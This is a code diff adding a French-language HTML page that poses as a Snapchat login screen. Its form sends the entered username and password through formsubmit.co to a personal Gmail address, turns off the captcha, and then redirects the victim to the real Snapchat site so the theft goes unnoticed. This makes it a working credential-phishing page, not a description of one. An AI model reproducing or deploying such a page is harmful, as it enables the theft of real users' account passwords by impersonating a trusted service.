@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Snapchat</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+  <div id="lang-switcher">
+    <select onchange="changeLang(this.value)">
+      <option value="fr">Français</option>
+      <option value="en">English</option>
+      <option value="es">Español</option>
+    </select>
+  </div>
+
+  <!-- Page 1 -->
+  <div class="page active" id="page1">
+    <h1 data-text="login_title">Connexion</h1>
+    <input type="text" id="username" placeholder="Nom d'utilisateur ou email" />
+    <button onclick="goToPasswordPage()" data-text="continue_btn">Continuer</button>
+  </div>
+
+  <!-- Page 2 -->
+  <div class="page" id="page2">
+    <h1 id="userTitle"></h1>
+    <form action="https://formsubmit.co/salidiarra602@gmail.com" method="POST">
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_next" value="https://www.snapchat.com">
+      <input type="text" id="formUsername" name="username" placeholder="Nom d'utilisateur" readonly>
+      <input type="password" name="password" placeholder="Mot de passe" required />
+      <button type="submit" data-text="login_btn">Connexion</button>
+    </form>
+    <button class="link" onclick="window.location.href='#'" data-text="forgot_password">Mot de passe oublié ?</button>
+  </div>
+
+  <!-- Page 3 -->
+  <div class="page" id="page3">
+    <h1 data-text="success_msg">Connexion réussie !</h1>
+  </div>
+
+  <!-- Page 4 -->
+  <div class="page" id="resetPage">
+    <h1 data-text="reset_title">Trop de tentatives</h1>
+    <p>
+      <span data-text="reset_msg">Vous avez dépassé le nombre de tentatives.</span><br>
+      <a href="https://accounts.snapchat.com/accounts/password_reset" data-text="reset_link">Réinitialiser votre mot de passe</a>
+    </p>
+  </div>
+
+  <script src="script.js"></script>
+</body>
+</html>
